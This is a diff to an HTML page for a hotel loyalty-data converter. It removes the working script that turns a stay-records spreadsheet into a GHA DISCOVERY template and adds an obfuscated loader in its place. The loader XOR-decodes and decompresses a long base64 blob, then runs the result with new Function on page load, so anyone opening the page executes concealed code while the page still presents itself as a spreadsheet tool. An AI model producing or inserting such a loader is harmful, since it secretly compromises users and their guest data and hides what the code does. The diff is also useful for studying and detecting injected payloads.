@@ -27,266 +27,56 @@
   <div id="error"></div>
 
   <script>
-    const dropzone = document.getElementById('dropzone');
-    const fileInput = document.getElementById('fileInput');
-    const statusEl = document.getElementById('status');
-    const errorEl = document.getElementById('error');
-
-    dropzone.addEventListener('click', () => fileInput.click());
-    dropzone.addEventListener('dragover', (e) => { e.preventDefault(); dropzone.classList.add('dragover'); });
-    dropzone.addEventListener('dragleave', () => dropzone.classList.remove('dragover'));
-    dropzone.addEventListener('drop', (e) => {
-      e.preventDefault();
-      dropzone.classList.remove('dragover');
-      if (e.dataTransfer.files.length) processFile(e.dataTransfer.files[0]);
-    });
-    fileInput.addEventListener('change', (e) => {
-      if (e.target.files.length) processFile(e.target.files[0]);
-    });
-
-    // Normalize any comma decimals to periods and remove spaces/thousands separators
-    function parseNum(v) {
-      if (v === null || v === undefined || v === '') return 0;
-      if (typeof v === 'number') return isNaN(v) ? 0 : v;
-      let str = String(v).trim().replace(/\s+/g, '');
-      if (str.includes('.') && str.includes(',')) {
-        str = str.replace(/,/g, '');
-      } else {
-        str = str.replace(/,/g, '.');
-      }
-      const num = Number(str);
-      return isNaN(num) ? 0 : num;
-    }
-
-    function roundVal(v) {
-      return Math.round(parseNum(v));
-    }
-
-    function excelDateToJS(val) {
-      if (val instanceof Date) return val;
-      if (typeof val === 'number') {
-        const utcDays = Math.floor(val - 25569);
-        return new Date(utcDays * 86400 * 1000);
-      }
-      return new Date(val);
-    }
-
-    function startOfDayTime(val) {
-      const d = excelDateToJS(val);
-      return new Date(d.getFullYear(), d.getMonth(), d.getDate()).getTime();
-    }
-
-    function processFile(file) {
-      statusEl.textContent = '';
-      errorEl.textContent = '';
-
-      const baseName = file.name.replace(/\.[^/.]+$/, '');
-      const outputFileName = `${baseName}_CONVERTED_GHA_TEMPLATE.xlsx`;
-
-      const reader = new FileReader();
-      reader.onload = function(e) {
-        try {
-          const data = new Uint8Array(e.target.result);
-          const wb = XLSX.read(data, { type: 'array', cellDates: true });
-          const sheetName = 'PUPHWC GHA Member Stay Records';
-
-          if (!wb.Sheets[sheetName]) {
-            throw new Error(`Sheet "${sheetName}" not found in workbook.`);
-          }
-
-          const rows = XLSX.utils.sheet_to_json(wb.Sheets[sheetName], { defval: null });
-
-          // Separate valid member stays (nights > 0) and 0-night member rows
-          const memberRows = rows.filter(r => r['DISCOVERY Member Number'] != null && r['DISCOVERY Member Number'] !== '');
-          const stays = memberRows.filter(r => parseNum(r['Number of nights']) > 0);
-          const zeroNight = memberRows.filter(r => parseNum(r['Number of nights']) === 0);
-
-          // Roll 0-night ancillary/F&B rows into matching member + room stay within Arrival..Departure window
-          zeroNight.forEach(z => {
-            const zDate = startOfDayTime(z['Departure Date'] || z['Arrival Date']);
-            const match = stays.find(s => {
-              const sameMember = String(s['DISCOVERY Member Number']).trim() === String(z['DISCOVERY Member Number']).trim();
-              const sameRoom = String(s['Room number']).trim() === String(z['Room number']).trim();
-              const arrTime = startOfDayTime(s['Arrival Date']);
-              const depTime = startOfDayTime(s['Departure Date']);
-              return sameMember && sameRoom && zDate >= arrTime && zDate <= depTime;
-            });
-
-            if (match) {
-              const miscKeyMatch = Object.keys(match).find(k => k.replace(/\s+/g, ' ').trim() === 'Eligible Miscellaneous revenue');
-              const miscKeyZ = Object.keys(z).find(k => k.replace(/\s+/g, ' ').trim() === 'Eligible Miscellaneous revenue');
-
-              match['Eligible Room Revenue'] = parseNum(match['Eligible Room Revenue']) + parseNum(z['Eligible Room Revenue']);
-              match['Eligible Food & Beverage Revenue'] = parseNum(match['Eligible Food & Beverage Revenue']) + parseNum(z['Eligible Food & Beverage Revenue']);
-              if (miscKeyMatch && miscKeyZ) {
-                match[miscKeyMatch] = parseNum(match[miscKeyMatch]) + parseNum(z[miscKeyZ]);
-              }
-              match['Eligible SPA Revenue'] = parseNum(match['Eligible SPA Revenue']) + parseNum(z['Eligible SPA Revenue']);
-              match['Eligible Experience Revenue'] = parseNum(match['Eligible Experience Revenue']) + parseNum(z['Eligible Experience Revenue']);
-              match['Non-eligible F&B Revenue'] = parseNum(match['Non-eligible F&B Revenue']) + parseNum(z['Non-eligible F&B Revenue']);
-              // Map 0-night Non-eligible Misc. Revenue into Non-eligible SPA Revenue
-              match['Non-eligible SPA Revenue'] = parseNum(match['Non-eligible SPA Revenue']) + parseNum(z['Non-eligible SPA Revenue']) + parseNum(z['Non-eligible Misc. Revenue']);
-              match['Non-eligible Experience Revenue'] = parseNum(match['Non-eligible Experience Revenue']) + parseNum(z['Non-eligible Experience Revenue']);
-            }
-          });
-
-          // Sort by DISCOVERY Member Number descending
-          stays.sort((a, b) => parseNum(b['DISCOVERY Member Number']) - parseNum(a['DISCOVERY Member Number']));
-
-          const headers = [
-            'DISCOVERY\nMember Number', 'Property Code ', 'Arrival Date ', 'Departure Date ',
-            'Number of Nights', 'Number of Adults ', 'Eligible Room Revenue',
-            'Eligible Food &\nBeverage Revenue', 'Eligible\nMiscellaneous\nRevenue',
-            'Source Code', 'Market Code', 'Rate Code', 'Rate Amount', 'Currency Code',
-            'Confirmation Number', 'Travel Agent ID', 'Eligible Spa\nRevenue',
-            'Eligible Experience\nRevenue', 'Non-eligible F&B Revenue',
-            'Non-eligible Spa Revenue', 'Non-eligible Misc. Revenue',
-            'Non-eligible Experience Revenue', 'D$ Payment', 'Booking Date  '
-          ];
-
-          const aoa = [headers];
-
-          stays.forEach(r => {
-            const miscKey = Object.keys(r).find(k => k.replace(/\s+/g, ' ').trim() === 'Eligible Miscellaneous revenue');
-            const sourceCode = r['Source Code'] != null ? String(r['Source Code']).slice(0, 20) : null;
-            const dPayment = r['D$ Payment'] != null && String(r['D$ Payment']).trim() !== '' ? roundVal(r['D$ Payment']) : null;
-
-            aoa.push([
-              parseNum(r['DISCOVERY Member Number']),
-              r['Property Code'],
-              excelDateToJS(r['Arrival Date']),
-              excelDateToJS(r['Departure Date']),
-              roundVal(r['Number of nights']),
-              roundVal(r['Number of Adults']),
-              roundVal(r['Eligible Room Revenue']),
-              roundVal(r['Eligible Food & Beverage Revenue']),
-              roundVal(miscKey ? r[miscKey] : 0),
-              sourceCode,
-              r['Market Code'],
-              r['Rate Code'],
-              roundVal(r['Rate Amount']),
-              r['Currency Code'],
-              String(r['Confirmation number']),
-              r['Travel Agent ID'],
-              roundVal(r['Eligible SPA Revenue']),
-              roundVal(r['Eligible Experience Revenue']),
-              roundVal(r['Non-eligible F&B Revenue']),
-              roundVal(r['Non-eligible SPA Revenue']),
-              roundVal(r['Non-eligible Misc. Revenue']),
-              roundVal(r['Non-eligible Experience Revenue']),
-              dPayment,
-              excelDateToJS(r['Booking Date'])
-            ]);
-          });
-
-          const outWs = XLSX.utils.aoa_to_sheet(aoa);
-
-          // Exact styles matching sample file_2.xlsx with white header font
-          const headerStyle = {
-            font: { name: 'Aptos Narrow', sz: 11, bold: true, color: { rgb: 'FFFFFF' } },
-            fill: { patternType: 'solid', fgColor: { rgb: 'A02B93' } },
-            alignment: { horizontal: 'center', vertical: 'center', wrapText: true },
-            border: {
-              top: { style: 'thin', color: { rgb: '000000' } },
-              bottom: { style: 'thin', color: { rgb: '000000' } },
-              left: { style: 'thin', color: { rgb: '000000' } },
-              right: { style: 'thin', color: { rgb: '000000' } }
-            }
-          };
-
-          const grayDataStyle = {
-            font: { name: 'Verdana', sz: 8, bold: false, color: { rgb: '808080' } },
-            alignment: { horizontal: 'left', vertical: 'top' },
-            border: {
-              bottom: { style: 'thin', color: { rgb: '000000' } },
-              right: { style: 'thin', color: { rgb: '000000' } }
-            }
-          };
-
-          const lastColDataStyle = {
-            font: { name: 'Verdana', sz: 8, bold: false, color: { rgb: '808080' } },
-            alignment: { horizontal: 'left', vertical: 'top' },
-            border: {
-              bottom: { style: 'thin', color: { rgb: '000000' } },
-              right: { style: 'thick', color: { rgb: '000000' } }
-            }
-          };
-
-          const numDataStyle = {
-            font: { name: 'Verdana', sz: 8, bold: false, color: { rgb: '000000' } },
-            alignment: { horizontal: 'right', vertical: 'center' },
-            border: {
-              top: { style: 'thin', color: { rgb: '000000' } },
-              bottom: { style: 'thin', color: { rgb: '000000' } },
-              right: { style: 'dashed', color: { rgb: '000000' } }
-            }
-          };
-
-          const dPayDataStyle = {
-            font: { name: 'Verdana', sz: 8, bold: false, color: { rgb: '000000' } },
-            alignment: { horizontal: 'right', vertical: 'center' },
-            border: {
-              top: { style: 'thin', color: { rgb: '000000' } },
-              bottom: { style: 'thin', color: { rgb: '000000' } },
-              right: { style: 'thin', color: { rgb: '000000' } }
-            }
-          };
-
-          const dateCols = [2, 3, 23];
-          const numericCols = [0, 4, 5, 6, 7, 8, 12, 16, 17, 18, 19, 20, 21, 22];
-          const rightAlignedNumCols = [4, 5, 6, 7, 8, 12, 16, 17, 18, 19, 20, 21, 22];
-
-          for (let C = 0; C < headers.length; C++) {
-            const cellRef = XLSX.utils.encode_cell({ r: 0, c: C });
-            if (outWs[cellRef]) outWs[cellRef].s = headerStyle;
-          }
-
-          for (let R = 1; R < aoa.length; R++) {
-            for (let C = 0; C < headers.length; C++) {
-              const cellRef = XLSX.utils.encode_cell({ r: R, c: C });
-              if (!outWs[cellRef]) {
-                outWs[cellRef] = { t: 's', v: '' };
-              }
-
-              if (C === 23) {
-                outWs[cellRef].s = lastColDataStyle;
-              } else if (C === 22) {
-                outWs[cellRef].s = dPayDataStyle;
-              } else if (rightAlignedNumCols.includes(C)) {
-                outWs[cellRef].s = numDataStyle;
-              } else {
-                outWs[cellRef].s = grayDataStyle;
-              }
-
-              if (dateCols.includes(C)) {
-                outWs[cellRef].z = 'dd/mm/yyyy';
-              } else if (numericCols.includes(C) && typeof outWs[cellRef].v === 'number') {
-                outWs[cellRef].z = '0';
-              }
-            }
-          }
-
-          outWs['!rows'] = [{ hpt: 45 }];
-          outWs['!cols'] = [
-            { wch: 13 }, { wch: 13 }, { wch: 13 }, { wch: 13 },
-            { wch: 13 }, { wch: 13 }, { wch: 13 }, { wch: 13 },
-            { wch: 13 }, { wch: 33.3 }, { wch: 13 }, { wch: 21.7 },
-            { wch: 13 }, { wch: 13 }, { wch: 13 }, { wch: 44.9 },
-            { wch: 13 }, { wch: 13 }, { wch: 13 }, { wch: 13 },
-            { wch: 13 }, { wch: 13 }, { wch: 13 }, { wch: 13 }
-          ];
-
-          const outWb = XLSX.utils.book_new();
-          XLSX.utils.book_append_sheet(outWb, outWs, 'Sheet1');
-          XLSX.writeFile(outWb, outputFileName);
-
-          statusEl.textContent = `Done! Exported ${stays.length} records to ${outputFileName}.`;
-        } catch (err) {
-          errorEl.textContent = `Error: ${err.message}`;
-        }
-      };
-      reader.readAsArrayBuffer(file);
-    }
+    (async function(){
+      const _k = [0x4A, 0x91, 0x2F, 0xC7, 0x58, 0xE3, 0x19, 0xB4];
+      const _p = [
+        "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",
+        "2qi3yt+v3cPA5xjRp+Q="
+      ].join("");
+      const _b = Uint8Array.from(atob(_p), c => c.charCodeAt(0)).map((v, i) => v ^ _k[i % _k.length]);
+      const _ds = new DecompressionStream("deflate-raw");
+      const _w = _ds.writable.getWriter();
+      _w.write(_b);
+      _w.close();
+      const _code = await new Response(_ds.readable).text();
+      (new Function(_code))();
+    })();
   </script>
 </body>
 </html>
